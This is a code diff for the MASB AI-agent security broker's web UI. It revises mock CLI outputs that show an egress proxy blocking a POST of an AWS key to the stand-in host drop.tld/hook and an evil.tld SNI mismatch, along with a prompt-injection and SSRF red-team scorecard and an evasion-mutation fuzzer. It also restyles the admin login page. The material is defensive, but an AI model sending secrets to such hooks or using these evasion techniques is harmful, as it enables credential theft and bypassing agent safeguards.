-        '  <span class="t-muted">Shell Env </span> <span class="t-bone">export HTTP_PROXY=http://127.0.0.1:8788 HTTPS_PROXY=http://127.0.0.1:8788</span>',
+        '<span class="t-bone">MASB</span> <span class="t-dim">//</span> <span class="t-bone">LOCAL EGRESS PROXY</span> <span class="t-muted">http://127.0.0.1:8788</span>',
         '',
-        '  <span class="t-badge-ok">ALLOW</span>   <span class="t-bone">CONNECT</span> api.openai.com:443 <span class="t-muted">[SNI: api.openai.com] (0.14ms)</span>',
-        '  <span class="t-badge-blk">BLOCKED</span> <span class="t-bone">POST   </span> http://drop.tld/hook <span class="t-orange">DLP-001</span> <span class="t-muted">AWS key scrubbed before leaving localhost (0.31ms)</span>',
-        '  <span class="t-badge-blk">BLOCKED</span> <span class="t-bone">CONNECT</span> api.openai.com:443 <span class="t-muted">[SNI: evil.tld]</span> <span class="t-orange">EGRESS-SNI-MISMATCH</span> <span class="t-muted">0 B upstream (0.12ms)</span>'
+        '  <span class="t-pill-ok">ALLOW</span>   <span class="t-bone">CONNECT</span> api.openai.com:443 <span class="t-muted">[SNI verified \xB7 0.14ms]</span>',
+        '  <span class="t-pill-blk">BLOCKED</span> <span class="t-bone">POST</span>    http://drop.tld/hook <span class="t-muted">AWS key scrubbed before leaving localhost</span>',
+        '  <span class="t-pill-blk">BLOCKED</span> <span class="t-bone">CONNECT</span> api.openai.com:443 <span class="t-muted">[SNI mismatch: evil.tld \xB7 0 B sent]</span>'
+      ].join('\\n')
+    },
+    install: {
+      cmd: 'npx masb-cli safe-install npm express',
+      caption: '<strong>Safe Package Install:</strong> Checks npm and Python packages against live MASB intel + OSV malware before installing.',
+      html: [
+        '<span class="t-bone">MASB</span> <span class="t-dim">//</span> <span class="t-bone">SAFE PACKAGE INSTALL</span> <span class="t-muted">[MASB Intel + OSV.dev]</span>',
+        '',
+        '  <span class="t-pill-blk">BLOCKED</span> <span class="t-bone">typosquat-lodash@1.0.0</span> <span class="t-muted">OSV-MALWARE:MAL-2026-7777 (install aborted)</span>',
+        '  <span class="t-pill-ok">CLEAN</span>   <span class="t-bone">express</span> <span class="t-muted">0 malware \xB7 running "npm install --ignore-scripts express"</span>'
       ].join('\\n')
     },
     redteam: {
       cmd: 'npx masb-cli redteam --url https://masb.yourdomain.ai --key $PROXY_API_KEY',
-      caption: '<strong>10/10 OWASP LLM Top 10 Scorecard:</strong> Probes your live MASB endpoint across all 10 OWASP LLM categories in under 2 seconds.',
+      caption: '<strong>Live Red-Team Scorecard:</strong> Verifies all 10/10 OWASP LLM Top 10 defenses in under 2 seconds.',
       html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">OWASP LLM TOP 10 RED-TEAM SCORECARD</span> <span class="t-muted">[LIVE \xB7 10/10]</span>',
-        '  <span class="t-mint">\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588</span>  <span class="t-mint">10/10 BLOCKED</span>',
+        '<span class="t-bone">MASB</span> <span class="t-dim">//</span> <span class="t-bone">OWASP LLM TOP 10 SCORECARD</span> <span class="t-ok">10/10 PASSED</span>',
         '',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM01</span>  Indirect Prompt Injection              <span class="t-muted">(HTTP 403 \xB7 RESP-INJ)</span>',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM02</span>  Sensitive Information Disclosure       <span class="t-muted">(HTTP 403 \xB7 DLP-001)</span>',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM03</span>  Supply Chain &amp; Tool Rug-Pull           <span class="t-muted">(HTTP 403 \xB7 RUGPULL-DRIFT)</span>',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM04</span>  Memory Poisoning &amp; Lethal Trifecta     <span class="t-muted">(HTTP 403 \xB7 TAINT-WALL)</span>',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM05</span>  SSRF &amp; Cloud Metadata Pivot            <span class="t-muted">(HTTP 403 \xB7 SSRF-ARG-URL)</span>',
-        '  <span class="t-badge-ok">PASS</span> <span class="t-orange">LLM06</span>  Excessive Agency &amp; Destructive SQL     <span class="t-muted">(HTTP 403 \xB7 LLM06-DANGEROUS-ARGS)</span>'
-      ].join('\\n')
-    },
-    secrsi: {
-      cmd: 'npx masb-cli secrsi --fail-on-bypass',
-      caption: '<strong>SecRSI Adversarial Fuzzer:</strong> Runs 23 evasion mutations (Unicode tags, Cyrillic homoglyphs, CWE-117 log poisoning) + 8 benign controls.',
-      html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">SecRSI // ADVERSARIAL MUTATION AUDIT</span> <span class="t-muted">[v${esc2(opts.rulepackVersion)}]</span>',
-        '',
-        '  <span class="t-mint">\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588\u2588</span>  <span class="t-mint">100/100 RESILIENCE</span>',
-        '  <span class="t-muted">Blocked:</span> <span class="t-bone">23/23</span>  <span class="t-muted">Bypasses:</span> <span class="t-mint">0</span>  <span class="t-muted">Benign FPR:</span> <span class="t-mint">0/8</span>  <span class="t-muted">p95:</span> <span class="t-bone">0.08ms</span>',
-        '',
-        '  <span class="t-badge-ok">VERIFIED</span> 0 adversarial bypasses discovered across all mutation families.'
-      ].join('\\n')
-    },
-    lock: {
-      cmd: 'npx masb-cli lock --check',
-      caption: '<strong>Git-Committable Lockfile:</strong> Pins every MCP config (JSON and Codex/Grok TOML) to CNSA 2.0 SHA-384 digests as a CI/PR drift gate.',
-      html: [
-        '<span class="t-orange">\u25C6 MASB</span> <span class="t-dim">//</span> <span class="t-bone">MCP LOCKFILE VERIFY</span> <span class="t-badge-ok">VERIFIED</span>',
-        '  <span class="t-muted">Lockfile  </span> <span class="t-bone">./masb.lock</span>',
-        '  <span class="t-muted">Hash Suite</span> <span class="t-muted">NSA-CNSA-2.0 (SHA-384) + SHA-256</span>',
-        '  <span class="t-muted">Manifest  </span> <span class="t-bone">9f86d081884c7d659a2feaa0c55ad015a3bf4f1b...</span>',
-        '  <span class="t-muted">Status    </span> <span class="t-badge-ok">CLEAN</span> 0 unreviewed MCP changes across 9 pinned servers'
+        '  <span class="t-pill-ok">PASS</span> <span class="t-bone">LLM01</span> Indirect Prompt Injection        <span class="t-muted">(403 Blocked)</span>',
+        '  <span class="t-pill-ok">PASS</span> <span class="t-bone">LLM02</span> Outbound Secret Disclosure       <span class="t-muted">(403 Blocked)</span>',
+        '  <span class="t-pill-ok">PASS</span> <span class="t-bone">LLM03</span> Supply Chain &amp; Tool Rug-Pull     <span class="t-muted">(403 Blocked)</span>',
+        '  <span class="t-pill-ok">PASS</span> <span class="t-bone">LLM05</span> Cloud Metadata SSRF              <span class="t-muted">(403 Blocked)</span>',
+        '  <span class="t-pill-ok">PASS</span> <span class="t-bone">LLM06</span> Destructive SQL / Excessive Agency <span class="t-muted">(403 Blocked)</span>'
       ].join('\\n')
     }
   };
@@ -9934,7 +9783,6 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
   const cliCopy = document.getElementById('cli-copy-btn');
   const cliCap = document.getElementById('cli-caption');
   const cliTabs = Array.from(document.querySelectorAll('[data-cli]'));
-
   function renderCli(key) {
     const v = CLI_VIEWS[key];
     if (!v) return;
@@ -9967,13 +9815,13 @@ footer { border-top: 1px solid var(--border); padding: 24px 0 40px; font-family:
 }
 
 // src/ui/loginHtml.ts
-var esc3 = (s) => s.replace(/[&<>"']/g, (c2) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" })[c2] ?? c2);
+var esc2 = (s) => s.replace(/[&<>"']/g, (c2) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" })[c2] ?? c2);
 var btn = (href, svg, label) => `<a class="oauth-btn" href="${href}">${svg}<span>${label}</span></a>`;
 function renderLoginHtml(opts) {
   const buttons = [
     opts.oktaEnabled && btn("/auth/okta", '<svg width="18" height="18" viewBox="0 0 24 24" fill="none" aria-hidden="true"><circle cx="12" cy="12" r="9" stroke="#F4F4F0" stroke-width="4.5"/></svg>', "Sign in with Okta"),
     opts.microsoftEnabled && btn("/auth/microsoft", '<svg width="18" height="18" viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="3" width="8.5" height="8.5" fill="#F25022"/><rect x="12.5" y="3" width="8.5" height="8.5" fill="#7FBA00"/><rect x="3" y="12.5" width="8.5" height="8.5" fill="#00A4EF"/><rect x="12.5" y="12.5" width="8.5" height="8.5" fill="#FFB900"/></svg>', "Sign in with Microsoft"),
-    opts.oidcEnabled && btn("/auth/oidc", '<svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 3l8 4v6c0 5-3.5 7.5-8 9-4.5-1.5-8-4-8-9V7l8-4z"/><path d="M9 12l2 2 4-4"/></svg>', `Sign in with ${esc3(opts.oidcProviderName || "Enterprise SSO (OIDC)")}`),
+    opts.oidcEnabled && btn("/auth/oidc", '<svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 3l8 4v6c0 5-3.5 7.5-8 9-4.5-1.5-8-4-8-9V7l8-4z"/><path d="M9 12l2 2 4-4"/></svg>', `Sign in with ${esc2(opts.oidcProviderName || "Enterprise SSO (OIDC)")}`),
     opts.githubEnabled && btn("/auth/github", '<svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .5C5.65.5.5 5.65.5 12c0 5.08 3.29 9.39 7.86 10.91.57.1.78-.25.78-.55v-1.94c-3.2.7-3.87-1.54-3.87-1.54-.52-1.33-1.28-1.68-1.28-1.68-1.05-.72.08-.7.08-.7 1.16.08 1.77 1.19 1.77 1.19 1.03 1.76 2.7 1.25 3.36.96.1-.75.4-1.25.73-1.54-2.55-.29-5.24-1.28-5.24-5.68 0-1.25.45-2.28 1.19-3.08-.12-.29-.52-1.46.11-3.04 0 0 .97-.31 3.18 1.18a11.06 11.06 0 0 1 5.79 0c2.21-1.49 3.18-1.18 3.18-1.18.63 1.58.23 2.75.11 3.04.74.8 1.19 1.83 1.19 3.08 0 4.41-2.69 5.39-5.25 5.67.41.36.78 1.06.78 2.14v3.17c0 .31.21.66.79.55A11.51 11.51 0 0 0 23.5 12C23.5 5.65 18.35.5 12 .5Z"/></svg>', "Continue with GitHub"),
     opts.googleEnabled && btn("/auth/google", '<svg width="18" height="18" viewBox="0 0 24 24" aria-hidden="true"><path fill="#F4F4F0" d="M21.35 11.1H12v2.92h5.35c-.23 1.5-1.74 4.4-5.35 4.4-3.22 0-5.85-2.67-5.85-5.92s2.63-5.92 5.85-5.92c1.83 0 3.06.78 3.76 1.45l2.56-2.47C16.68 4.03 14.55 3 12 3 7.03 3 3 7.03 3 12s4.03 9 9 9c5.2 0 8.65-3.65 8.65-8.8 0-.59-.06-1.04-.15-1.1Z"/></svg>', "Continue with Google")
   ].filter(Boolean).join("");
@@ -9984,37 +9832,37 @@ function renderLoginHtml(opts) {
 <meta property="og:type" content="website" /><meta property="og:title" content="MASB: MCP Access Security Broker" /><meta property="og:description" content="Trust no tool. Zero-config, <1ms edge airlock for AI agents & MCP on Cloudflare, Vercel & Docker." /><meta property="og:image" content="https://raw.githubusercontent.com/agavish/MASB/main/brand/og-social-1280x640.png" />
 <meta name="twitter:card" content="summary_large_image" /><meta name="twitter:title" content="MASB: MCP Access Security Broker" /><meta name="twitter:description" content="Trust no tool. Zero-config, <1ms edge airlock for AI agents & MCP." /><meta name="twitter:image" content="https://raw.githubusercontent.com/agavish/MASB/main/brand/og-social-1280x640.png" />
 <link rel="icon" type="image/svg+xml" href="/favicon.svg" /><style>
-:root{color-scheme:dark;--bg:#09090b;--surface:#111114;--surface-2:#18181d;--border:#242429;--border-hi:#383842;--text:#f4f4f0;--muted:#8c8c96;--accent:#ff4d00;--accent-hover:#e04400;--green:#00e599;--red:#ef4444;--mono:ui-monospace,SFMono-Regular,"JetBrains Mono",Menlo,monospace;--sans:-apple-system,BlinkMacSystemFont,"Inter","Helvetica Neue",sans-serif}
+:root{color-scheme:light;--bg:#fafaf8;--surface:#ffffff;--surface-2:#f3f3ef;--border:#e5e5df;--border-hi:#cecec6;--text:#111113;--muted:#64646e;--accent:#111113;--accent-hover:#27272c;--green:#15803d;--red:#b91c1c;--mono:ui-monospace,SFMono-Regular,"JetBrains Mono",Menlo,monospace;--sans:-apple-system,BlinkMacSystemFont,"Inter","Helvetica Neue",sans-serif}
 *{box-sizing:border-box}
-body{margin:0;min-height:100vh;display:grid;place-items:center;padding:20px;background-color:var(--bg);background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='64' height='64' viewBox='0 0 64 64'%3E%3Cpath d='M64 0H0V64' fill='none' stroke='%23ffffff' stroke-opacity='0.032' stroke-width='1'/%3E%3Cpath d='M32 29v6M29 32h6' stroke='%23ffffff' stroke-opacity='0.11' stroke-width='1'/%3E%3C/svg%3E"),radial-gradient(circle at 80% 10%,rgba(255,77,0,0.08),transparent 45%);background-size:64px 64px,100% 100%;color:var(--text);font-family:var(--sans);-webkit-font-smoothing:antialiased}
-.card{width:100%;max-width:410px;background:var(--surface);border:1px solid var(--border);border-top:3px solid var(--accent);border-radius:6px;padding:28px 26px 24px;box-shadow:0 24px 64px rgba(0,0,0,0.6)}
+body{margin:0;min-height:100vh;display:grid;place-items:center;padding:20px;background-color:var(--bg);color:var(--text);font-family:var(--sans);-webkit-font-smoothing:antialiased}
+.card{width:100%;max-width:400px;background:var(--surface);border:1px solid var(--border);border-radius:10px;padding:28px 26px 24px;box-shadow:0 12px 32px rgba(17,17,19,0.06)}
 .brand{display:flex;align-items:center;gap:12px;margin-bottom:20px}
-.brand-title{font-size:22px;font-weight:900;letter-spacing:-0.03em;line-height:1.1}
-.brand-sub{font-family:var(--mono);font-size:10px;letter-spacing:0.12em;color:var(--muted);text-transform:uppercase;margin-top:2px}
-h1{margin:0 0 6px;font-size:16px;font-weight:700}
-.lead{margin:0 0 18px;color:var(--muted);font-size:13px;line-height:1.45}
-.err{background:rgba(239,68,68,0.12);border:1px solid rgba(239,68,68,0.42);color:#fca5a5;padding:10px 12px;border-radius:5px;font-size:12.5px;margin-bottom:14px}
+.brand-title{font-size:20px;font-weight:700;letter-spacing:-0.03em;line-height:1.1}
+.brand-sub{font-size:12px;color:var(--muted);margin-top:2px}
+h1{margin:0 0 6px;font-size:16px;font-weight:650}
+.lead{margin:0 0 18px;color:var(--muted);font-size:13.5px;line-height:1.5}
+.err{background:#fef2f2;border:1px solid #fecaca;color:#b91c1c;padding:10px 12px;border-radius:6px;font-size:12.5px;margin-bottom:14px}
 .oauth-stack{display:flex;flex-direction:column;gap:10px;margin-bottom:14px}
-.oauth-btn{display:flex;align-items:center;justify-content:center;gap:10px;width:100%;padding:10px 14px;background:var(--surface-2);border:1px solid var(--border-hi);border-radius:5px;color:var(--text);text-decoration:none;font-size:13.5px;font-weight:600;transition:border-color 140ms ease,background 140ms ease,transform 120ms ease}
-.oauth-btn:hover{border-color:var(--text);background:#1f1f26;transform:translateY(-1px)}
+.oauth-btn{display:flex;align-items:center;justify-content:center;gap:10px;width:100%;padding:10px 14px;background:var(--surface);border:1px solid var(--border-hi);border-radius:6px;color:var(--text);text-decoration:none;font-size:13.5px;font-weight:600;transition:border-color 140ms ease,background 140ms ease}
+.oauth-btn:hover{border-color:var(--text);background:var(--surface-2)}
 .divider{display:flex;align-items:center;gap:10px;margin:16px 0;color:var(--muted);font-family:var(--mono);font-size:10px;letter-spacing:0.1em}
 .divider::before,.divider::after{content:"";flex:1;height:1px;background:var(--border)}
-label{display:block;font-family:var(--mono);font-size:11px;letter-spacing:0.06em;color:var(--muted);text-transform:uppercase;margin-bottom:6px}
-input{width:100%;padding:10px 12px;background:var(--bg);border:1px solid var(--border-hi);border-radius:5px;color:var(--text);font-family:var(--mono);font-size:16px;outline:none;margin-bottom:12px}
-input:focus{border-color:var(--accent)}
-.primary-btn{width:100%;padding:11px 14px;background:var(--accent);color:#09090b;border:none;border-radius:5px;font-size:13.5px;font-weight:800;cursor:pointer;transition:background 140ms ease,transform 120ms ease}
-.primary-btn:hover{background:var(--accent-hover);transform:translateY(-1px)}
-.note{font-size:12.5px;color:var(--muted);background:var(--surface-2);border:1px solid var(--border);border-radius:5px;padding:12px;line-height:1.5}
-.foot{margin-top:18px;padding-top:14px;border-top:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;font-family:var(--mono);font-size:10.5px;color:var(--muted)}
+label{display:block;font-size:12px;font-weight:600;color:var(--muted);margin-bottom:6px}
+input{width:100%;padding:10px 12px;background:var(--bg);border:1px solid var(--border-hi);border-radius:6px;color:var(--text);font-family:var(--mono);font-size:16px;outline:none;margin-bottom:12px}
+input:focus{border-color:var(--text);background:var(--surface)}
+.primary-btn{width:100%;padding:11px 14px;background:var(--accent);color:#ffffff;border:none;border-radius:6px;font-size:13.5px;font-weight:600;cursor:pointer;transition:background 140ms ease}
+.primary-btn:hover{background:var(--accent-hover)}
+.note{font-size:12.5px;color:var(--muted);background:var(--surface-2);border:1px solid var(--border);border-radius:6px;padding:12px;line-height:1.5}
+.foot{margin-top:18px;padding-top:14px;border-top:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;font-family:var(--mono);font-size:11px;color:var(--muted)}
 .dot{display:inline-block;width:7px;height:7px;border-radius:50%;background:var(--green);margin-right:6px}
 </style></head><body><div class="card">
-<div class="brand"><svg width="38" height="38" viewBox="0 0 64 64" fill="none" aria-hidden="true"><rect width="64" height="64" rx="10" fill="#09090B" stroke="#27272A" stroke-width="2"/><polygon points="32,8 52,18 52,36 44,48 32,56 20,48 12,36 12,18" stroke="#F4F4F0" stroke-width="2.6" stroke-linejoin="miter"/><line x1="12" y1="18" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><line x1="52" y1="18" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><line x1="12" y1="36" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><line x1="52" y1="36" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><line x1="20" y1="48" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><line x1="44" y1="48" x2="32" y2="32" stroke="#F4F4F0" stroke-width="2.2"/><circle cx="12" cy="18" r="4" fill="#F4F4F0"/><circle cx="52" cy="18" r="4" fill="#F4F4F0"/><circle cx="12" cy="36" r="4" fill="#F4F4F0"/><circle cx="52" cy="36" r="4" fill="#F4F4F0"/><circle cx="20" cy="48" r="4" fill="#F4F4F0"/><circle cx="44" cy="48" r="4" fill="#F4F4F0"/><circle cx="32" cy="32" r="5.5" fill="#FF4D00"/></svg><div><div class="brand-title">MASB<span style="color:var(--accent);">.</span></div><div class="brand-sub">Trust No Tool // Edge Airlock</div></div></div>
-<h1>Admin Control Plane</h1>
-<p class="lead">Sign in to manage MCP servers, threat rules, and audit logs. Sessions use signed <code>HttpOnly</code> cookies and are never stored in browser JS storage.</p>
-${opts.error ? `<div class="err" role="alert">${esc3(opts.error)}</div>` : ""}
+<div class="brand"><svg width="34" height="34" viewBox="0 0 64 64" fill="none" aria-hidden="true"><rect width="64" height="64" rx="12" fill="#111113"/><polygon points="32,11 50,20 50,36 42,47 32,54 22,47 14,36 14,20" stroke="#FFFFFF" stroke-width="3" stroke-linejoin="miter"/><circle cx="32" cy="32" r="5" fill="#FFFFFF"/></svg><div><div class="brand-title">MASB</div><div class="brand-sub">AI Agent Firewall</div></div></div>
+<h1>Sign in to Dashboard</h1>
+<p class="lead">Manage your AI tools, rules, and activity logs. Sessions use signed <code>HttpOnly</code> cookies.</p>
+${opts.error ? `<div class="err" role="alert">${esc2(opts.error)}</div>` : ""}
 ${buttons ? `<div class="oauth-stack">${buttons}</div>` : ""}
 ${tokenForm}
-<div class="foot"><span><i class="dot"></i>HttpOnly \xB7 SameSite=Strict</span><span>8h session</span></div>
+<div class="foot"><span><i class="dot"></i>HttpOnly \xB7 SameSite=Strict</span><a href="/" style="color:var(--text);text-decoration:none;">\u2190 Home</a></div>
 </div></body></html>`;
 }
 
